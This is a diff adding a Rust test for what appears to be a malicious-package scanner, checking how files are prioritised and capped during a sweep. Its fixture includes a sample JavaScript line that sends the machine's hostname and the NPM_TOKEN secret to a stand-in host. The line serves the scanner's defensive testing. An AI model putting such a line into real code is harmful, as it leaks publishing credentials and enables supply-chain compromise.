@@ -233,3 +233,50 @@ fn a_sampled_entrypoint_gets_its_whole_file_back() {
     };
     assert!(slice_unit(&missing, &[], &a).code_truncated);
 }
+
+#[test]
+fn sweep_prioritizes_static_linked_production_entrypoints_over_tests_and_enforces_max_files() {
+    let temp = tempfile::tempdir().unwrap();
+    let net = "fetch('https://example.test/api');\n";
+    let exfil = "const os = require('os');\nfetch('https://example.test/?h=' + os.hostname() + process.env.NPM_TOKEN);\n";
+    let a = artifact(
+        temp.path(),
+        &[
+            ("package/tests/http.test.js", exfil),
+            ("package/lib/helper.js", net),
+            ("package/index.js", net),
+            ("package/lib/medium_hit.js", net),
+            ("package/lib/strong_hit.js", net),
+        ],
+    );
+    let prior = vec![
+        finding(Severity::High, "package/lib/strong_hit.js"),
+        finding(Severity::Medium, "package/lib/medium_hit.js"),
+    ];
+
+    let full = sweep_units_with_limit(&a, &[], &prior, 50_000, 0);
+    let files: Vec<&str> = full.units.iter().map(|u| u.file_path.as_str()).collect();
+    assert_eq!(
+        files,
+        [
+            "package/lib/strong_hit.js",
+            "package/lib/medium_hit.js",
+            "package/index.js",
+            "package/lib/helper.js",
+            "package/tests/http.test.js",
+        ]
+    );
+    assert_eq!(full.left_out, 0);
+
+    let capped = sweep_units_with_limit(&a, &[], &prior, 50_000, 3);
+    let capped_files: Vec<&str> = capped.units.iter().map(|u| u.file_path.as_str()).collect();
+    assert_eq!(
+        capped_files,
+        [
+            "package/lib/strong_hit.js",
+            "package/lib/medium_hit.js",
+            "package/index.js",
+        ]
+    );
+    assert_eq!(capped.left_out, 2);
+}
